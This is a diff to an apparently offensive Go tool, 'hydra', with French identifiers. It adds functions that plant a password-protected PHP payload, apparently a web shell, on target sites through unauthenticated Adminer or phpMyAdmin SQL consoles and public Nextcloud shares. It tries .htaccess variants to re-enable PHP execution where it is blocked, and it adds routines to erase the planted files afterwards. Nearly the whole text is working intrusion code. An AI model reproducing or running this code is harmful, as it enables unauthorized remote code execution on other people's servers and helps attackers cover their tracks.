@@ -7,11 +7,14 @@ import (
 	"io"
 	"net/http"
 	"net/url"
+	"path"
 	"strings"
 	"time"
 
 	"hydra/internal/cpanel"
 	"hydra/internal/ftp"
+	"hydra/internal/htaccess"
+	"hydra/internal/nuage"
 	"hydra/internal/pma"
 	"hydra/internal/sftp"
 	"hydra/internal/upload"
@@ -239,6 +242,41 @@ func DeployerEndpoint(ctx context.Context, cible, chemin, typeVecteur string) (s
 	return "", fmt.Errorf("depot %s impossible: %w", typeVecteur, derniere)
 }
 
+// lire recupere le corps d'une URL pour juger de l'execution.
+func lire(ctx context.Context, lien string) ([]byte, error) {
+	demande, err := http.NewRequestWithContext(ctx, http.MethodGet, lien, nil)
+	if err != nil {
+		return nil, err
+	}
+	client := &http.Client{Timeout: 10 * time.Second}
+	reponse, err := client.Do(demande)
+	if err != nil {
+		return nil, err
+	}
+	defer reponse.Body.Close()
+	corps, _ := io.ReadAll(io.LimitReader(reponse.Body, 64*1024))
+	if reponse.StatusCode >= 400 {
+		return corps, fmt.Errorf("lecture en HTTP %d", reponse.StatusCode)
+	}
+	return corps, nil
+}
+
+// activerPHP depose un .htaccess reactivant PHP puis reverifie le lien.
+func activerPHP(ctx context.Context, ecrire func(nom string, contenu []byte) error, retirer func(nom string), lien string) bool {
+	for _, variante := range htaccess.Variantes {
+		if err := ecrire(".htaccess", variante); err != nil {
+			continue
+		}
+		if corps, err := lire(ctx, lien); err == nil && htaccess.Execute(corps) {
+			return true
+		}
+		if err := ecrire(".htaccess", []byte("#\n")); err != nil {
+			retirer(".htaccess")
+		}
+	}
+	return false
+}
+
 // DeployerPMA depose la charge utile par une requete SQL sur un Adminer ouvert.
 func DeployerPMA(ctx context.Context, cible, cheminPage string) (string, error) {
 	if cheminPage == "" {
@@ -247,24 +285,75 @@ func DeployerPMA(ctx context.Context, cible, cheminPage string) (string, error) 
 	motDePasse := MotDePasse()
 	var derniere error
 	for _, extension := range []string{".php", ".phtml"} {
-		nom := "wp-" + strings.ToLower(motDePasse[:6]) + extension
-		for _, dossier := range pma.Dossiers(cible) {
+		nom := pma.Prefixe + strings.ToLower(motDePasse[:6]) + extension
+		for _, place := range pma.Dossiers(cible) {
 			for _, schema := range []string{"https", "http"} {
 				page := schema + "://" + cible + cheminPage
-				if err := pma.Ecrire(ctx, page, dossier, nom, Charge(motDePasse)); err != nil {
+				if err := pma.Ecrire(ctx, page, place.Absolu, nom, Charge(motDePasse)); err != nil {
 					derniere = err
 					continue
 				}
-				lien := schema + "://" + cible + "/" + nom + "?pass=" + url.QueryEscape(motDePasse)
+				lien := schema + "://" + cible + place.Url + nom + "?pass=" + url.QueryEscape(motDePasse)
 				if err := verifier(ctx, lien); err != nil {
 					derniere = err
 					continue
+				}
+				if corps, err := lire(ctx, lien); err == nil && !htaccess.Execute(corps) {
+					ecrire := func(n string, c []byte) error { return pma.EcrirePma(ctx, page, place.Absolu, n, c) }
+					retirer := func(n string) {
+						_ = pma.EcrirePma(ctx, page, place.Absolu, pma.NomNettoyeur, pma.Nettoyeur)
+						_ = pma.Supprimer(ctx, schema+"://"+cible+place.Url+pma.NomNettoyeur, n)
+					}
+					if !activerPHP(ctx, ecrire, retirer, lien) {
+						derniere = fmt.Errorf("php inactif dans %s", place.Absolu)
+						continue
+					}
 				}
 				return lien, nil
 			}
 		}
 	}
 	return "", fmt.Errorf("depot SQL impossible: %w", derniere)
+}
+
+// DeployerPMApma depose la charge utile par une requete SQL sur un
+// phpMyAdmin ouvert, sans identifiant.
+func DeployerPMApma(ctx context.Context, cible, cheminPage string) (string, error) {
+	if cheminPage == "" {
+		return "", fmt.Errorf("chemin de page absent")
+	}
+	motDePasse := MotDePasse()
+	var derniere error
+	for _, extension := range []string{".php", ".phtml"} {
+		nom := pma.Prefixe + strings.ToLower(motDePasse[:6]) + extension
+		for _, place := range pma.Dossiers(cible) {
+			for _, schema := range []string{"https", "http"} {
+				page := schema + "://" + cible + cheminPage
+				if err := pma.EcrirePma(ctx, page, place.Absolu, nom, Charge(motDePasse)); err != nil {
+					derniere = err
+					continue
+				}
+				lien := schema + "://" + cible + place.Url + nom + "?pass=" + url.QueryEscape(motDePasse)
+				if err := verifier(ctx, lien); err != nil {
+					derniere = err
+					continue
+				}
+				if corps, err := lire(ctx, lien); err == nil && !htaccess.Execute(corps) {
+					ecrire := func(n string, c []byte) error { return pma.EcrirePma(ctx, page, place.Absolu, n, c) }
+					retirer := func(n string) {
+						_ = pma.EcrirePma(ctx, page, place.Absolu, pma.NomNettoyeur, pma.Nettoyeur)
+						_ = pma.Supprimer(ctx, schema+"://"+cible+place.Url+pma.NomNettoyeur, n)
+					}
+					if !activerPHP(ctx, ecrire, retirer, lien) {
+						derniere = fmt.Errorf("php inactif dans %s", place.Absolu)
+						continue
+					}
+				}
+				return lien, nil
+			}
+		}
+	}
+	return "", fmt.Errorf("depot SQL phpMyAdmin impossible: %w", derniere)
 }
 
 // SupprimerEndpoint retire un depot fait par un gestionnaire de fichiers.
@@ -402,4 +491,118 @@ func SupprimerFormulaire(lien string) {
 		return
 	}
 	reponse.Body.Close()
+}
+
+// SupprimerPMApma retire les fichiers deposes par SQL sur un phpMyAdmin en
+// deposant un nettoyeur puis en l'appelant.
+func SupprimerPMApma(ctx context.Context, cible, cheminPage, urlDepot string) {
+	adresse, err := url.Parse(urlDepot)
+	if err != nil {
+		return
+	}
+	coupe := strings.LastIndex(adresse.Path, "/")
+	if coupe < 0 {
+		return
+	}
+	dossierUrl := adresse.Path[:coupe+1]
+	for _, place := range pma.Dossiers(cible) {
+		if place.Url != dossierUrl {
+			continue
+		}
+		page := adresse.Scheme + "://" + cible + cheminPage
+		_ = pma.EcrirePma(ctx, page, place.Absolu, pma.NomNettoyeur, pma.Nettoyeur)
+		if err := pma.Supprimer(ctx, adresse.Scheme+"://"+cible+place.Url+pma.NomNettoyeur, path.Base(adresse.Path)); err == nil {
+			return
+		}
+	}
+}
+
+// SupprimerPMA retire les fichiers deposes par SQL sur un Adminer ouvert.
+func SupprimerPMA(ctx context.Context, cible, cheminPage, urlDepot string) {
+	adresse, err := url.Parse(urlDepot)
+	if err != nil {
+		return
+	}
+	coupe := strings.LastIndex(adresse.Path, "/")
+	if coupe < 0 {
+		return
+	}
+	dossierUrl := adresse.Path[:coupe+1]
+	for _, place := range pma.Dossiers(cible) {
+		if place.Url != dossierUrl {
+			continue
+		}
+		page := adresse.Scheme + "://" + cible + cheminPage
+		_ = pma.Ecrire(ctx, page, place.Absolu, pma.NomNettoyeur, pma.Nettoyeur)
+		if err := pma.Supprimer(ctx, adresse.Scheme+"://"+cible+place.Url+pma.NomNettoyeur, path.Base(adresse.Path)); err == nil {
+			return
+		}
+	}
+}
+
+// DeployerNuage depose la charge utile dans un partage public Nextcloud.
+func DeployerNuage(ctx context.Context, cible, cheminPage string) (string, error) {
+	jeton := jetonPartage(cheminPage)
+	if jeton == "" {
+		return "", fmt.Errorf("jeton de partage absent")
+	}
+	milieu := "/"
+	if i := strings.Index(cheminPage, "public.php/dav/files/"); i > 1 {
+		milieu = cheminPage[:i]
+	}
+	motDePasse := MotDePasse()
+	var derniere error
+	for _, extension := range []string{".php", ".txt"} {
+		nom := pma.Prefixe + strings.ToLower(motDePasse[:6]) + extension
+		for _, schema := range []string{"https", "http"} {
+			racine := schema + "://" + cible + milieu
+			if err := nuage.Ecrire(ctx, strings.TrimSuffix(racine, "/"), jeton, nom, Charge(motDePasse)); err != nil {
+				derniere = err
+				continue
+			}
+			lien := racine + "public.php/dav/files/" + jeton + "/" + nom + "?pass=" + url.QueryEscape(motDePasse)
+			if err := verifier(ctx, lien); err != nil {
+				derniere = err
+				continue
+			}
+			if corps, err := lire(ctx, lien); err == nil && !htaccess.Execute(corps) {
+				racine := strings.TrimSuffix(racine, "/")
+				ecrire := func(n string, c []byte) error { return nuage.Ecrire(ctx, racine, jeton, n, c) }
+				retirer := func(n string) { _ = nuage.Supprimer(ctx, racine, jeton, n) }
+				if !activerPHP(ctx, ecrire, retirer, lien) {
+					derniere = fmt.Errorf("php inactif dans le partage")
+					continue
+				}
+			}
+			return lien, nil
+		}
+	}
+	return "", fmt.Errorf("depot Nextcloud impossible: %w", derniere)
+}
+
+// SupprimerNuage retire un fichier depose dans un partage public Nextcloud.
+func SupprimerNuage(cible, cheminPage, urlDepot string) {
+	adresse, err := url.Parse(urlDepot)
+	if err != nil {
+		return
+	}
+	jeton := jetonPartage(cheminPage)
+	if jeton == "" {
+		return
+	}
+	milieu := "/"
+	if i := strings.Index(cheminPage, "public.php/dav/files/"); i > 1 {
+		milieu = cheminPage[:i]
+	}
+	_ = nuage.Supprimer(context.Background(), strings.TrimSuffix(adresse.Scheme+"://"+cible+milieu, "/"), jeton, path.Base(adresse.Path))
+}
+
+// jetonPartage extrait le jeton d'un chemin de partage public Nextcloud.
+func jetonPartage(chemin string) string {
+	const marque = "public.php/dav/files/"
+	i := strings.Index(chemin, marque)
+	if i < 0 {
+		return ""
+	}
+	return strings.Trim(chemin[i+len(marque):], "/")
 }
